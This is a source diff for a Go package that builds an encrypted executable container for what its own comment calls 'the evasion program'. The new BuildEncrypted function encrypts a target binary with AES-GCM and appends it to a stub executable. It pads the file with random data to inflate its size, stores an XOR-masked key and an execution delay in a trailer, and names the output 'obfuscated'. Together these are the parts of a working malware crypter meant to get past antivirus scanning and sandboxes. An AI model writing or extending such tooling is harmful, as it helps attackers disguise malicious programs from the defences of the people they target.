@@ -1,7 +1,8 @@
 // Package hb implements the on-disk container used by the evasion program.
 //
-// A stub executable is copied first, then the encrypted target, optional
-// padding and a fixed-size trailer at the very end of the file. The trailer
+// The container is intentionally simple. A stub executable is copied, the
+// encrypted target is appended after it, optional padding is appended to
+// inflate the file size, and a fixed-size trailer at the very end of the file
 // records where the ciphertext lives and how to decrypt it.
 //
 // This is a teaching format, not a cryptographic standard. The key is stored
@@ -10,9 +11,17 @@
 package hb
 
 import (
+	"crypto/aes"
+	"crypto/cipher"
+	"crypto/rand"
 	"encoding/binary"
 	"errors"
+	"fmt"
+	"io"
+	mrand "math/rand"
 	"os"
+	"path/filepath"
+	"time"
 )
 
 const (
@@ -23,6 +32,9 @@ const (
 	TrailerSize = 72
 	// keyMask is applied to the stored AES key so it does not appear verbatim.
 	keyMask = 0x5A
+	// maxAddSizeMB caps --add-size so a typo cannot overflow the byte
+	// calculation or accidentally fill the disk.
+	maxAddSizeMB = 10 * 1024 // 10 GiB
 )
 
 // Meta describes where the encrypted payload is and how to open it.
@@ -75,4 +87,121 @@ func ReadMeta(exePath string) (*Meta, error) {
 		return nil, errors.New("trailer points outside of the file")
 	}
 	return m, nil
+}
+
+// BuildEncrypted creates outPath from the given stub and plaintext target.
+// addSizeMB is the amount of random padding to append.
+func BuildEncrypted(stub, plain []byte, outPath string, delaySeconds uint32, addSizeMB uint32) (int64, error) {
+
+	if len(stub) == 0 {
+		return 0, errors.New("stub is empty")
+	}
+	if len(plain) == 0 {
+		return 0, errors.New("target is empty")
+	}
+	if addSizeMB > maxAddSizeMB {
+		return 0, fmt.Errorf("add-size must be <= %d MB", maxAddSizeMB)
+	}
+
+	key := make([]byte, 32)
+	// rand.Read() return error and number of byte writting
+	if _, err := rand.Read(key); err != nil {
+		return 0, err
+	}
+	block, err := aes.NewCipher(key)
+	if err != nil {
+		return 0, err
+	}
+	gcm, err := cipher.NewGCM(block)
+	if err != nil {
+		return 0, err
+	}
+	nonce := make([]byte, gcm.NonceSize())
+	if _, err := rand.Read(nonce); err != nil {
+		return 0, err
+	}
+	ciphertext := gcm.Seal(nil, nonce, plain, nil)
+
+	out, err := os.Create(outPath)
+	if err != nil {
+		return 0, err
+	}
+
+	// If anything below fails, remove the partial file instead of leaving a
+	// corrupt container behind. success is set only once the file is complete.
+	success := false
+	defer func() {
+		if !success {
+			_ = os.Remove(outPath)
+		}
+	}()
+	defer out.Close()
+
+	if _, err := out.Write(stub); err != nil {
+		return 0, err
+	}
+	offset := uint64(len(stub))
+	if _, err := out.Write(ciphertext); err != nil {
+		return 0, err
+	}
+
+	if addSizeMB > 0 {
+		if err := writePadding(out, int64(addSizeMB)*1024*1024); err != nil {
+			return 0, err
+		}
+	}
+
+	trailer := make([]byte, TrailerSize)
+	copy(trailer[0:8], Magic)
+	binary.LittleEndian.PutUint64(trailer[8:16], offset)
+	binary.LittleEndian.PutUint64(trailer[16:24], uint64(len(ciphertext)))
+	copy(trailer[24:36], nonce)
+	binary.LittleEndian.PutUint32(trailer[36:40], delaySeconds)
+	for i := 0; i < 32; i++ {
+		trailer[40+i] = key[i] ^ keyMask
+	}
+	if _, err := out.Write(trailer); err != nil {
+		return 0, err
+	}
+	if err := out.Sync(); err != nil {
+		return 0, err
+	}
+
+	st, err := out.Stat()
+	if err != nil {
+		return 0, err
+	}
+	success = true
+	return st.Size(), nil
+}
+
+var paddingSource = mrand.New(mrand.NewSource(time.Now().UnixNano()))
+
+func writePadding(w io.Writer, total int64) error {
+	const chunk = 1 << 20 // 1M
+	buf := make([]byte, chunk)
+	written := int64(0)
+	for written < total {
+		n := int64(chunk)
+		if total-written < n {
+			n = total - written
+		}
+		if _, err := paddingSource.Read(buf[:n]); err != nil {
+			return err
+		}
+		if _, err := w.Write(buf[:n]); err != nil {
+			return err
+		}
+		written += n
+	}
+	return nil
+}
+
+// ResolveOutput returns a sensible output path when the user omits one.
+func ResolveOutput(target, output string) string {
+	if output != "" {
+		return output
+	}
+	ext := filepath.Ext(target)
+	return "obfuscated" + ext
 }
